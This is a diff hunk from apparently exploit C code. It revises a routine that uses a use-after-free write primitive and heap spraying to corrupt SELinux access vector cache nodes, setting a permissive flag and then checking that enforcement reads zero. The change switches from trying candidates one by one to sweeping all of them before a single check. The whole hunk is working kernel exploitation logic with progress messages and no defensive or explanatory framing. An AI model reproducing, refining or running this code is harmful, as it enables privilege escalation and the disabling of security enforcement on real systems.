@@ -2279,24 +2279,27 @@ int main(int argc, char **argv) {
             printf("[-] avc: no candidate node\n");
             break;
         }
-        /* Newest candidate first: security:setenforce is checked after
-         * the (prewarmed) open/file decisions.  One real sweep only; a
-         * failed sweep stops instead of blindly re-firing. */
-        for (int ci = (int)(rb.ncand > 8 ? 8 : rb.ncand) - 1;
-             ci >= 0 && !avc_ok; ci--) {
-            for (int t = 0; t < 2 && !avc_ok; t++) {
-                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);
+        /* Apply the permissive flag to every candidate node in one
+         * sweep, then test setenforce once.  With file:write and
+         * security:setenforce both allocated in the window, this hits
+         * the right node regardless of ordering. */
+        {
+            int rep_n = (int)(rb.ncand > 8 ? 8 : rb.ncand);
+
+            for (int ci = 0; ci < rep_n; ci++) {
+                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
+                                       spread_ms);
                 spray_drain();
-                usleep(50000);
-                if (write(go, "R", 1) != 1)
-                    break;
-                if (read_full(st, &enf, sizeof(enf)) != 0)
-                    break;
-                printf("[*] avc: cand[%d] try %d enforce=%u\n",
-                       ci, t + 1, enf);
-                if (enf == 0)
-                    avc_ok = 1;
+                usleep(20000);
             }
+            if (write(go, "R", 1) != 1)
+                break;
+            if (read_full(st, &enf, sizeof(enf)) != 0)
+                break;
+            printf("[*] avc: all-cand (%d) sweep enforce=%u\n",
+                   rep_n, enf);
+            if (enf == 0)
+                avc_ok = 1;
         }
         break;
     }
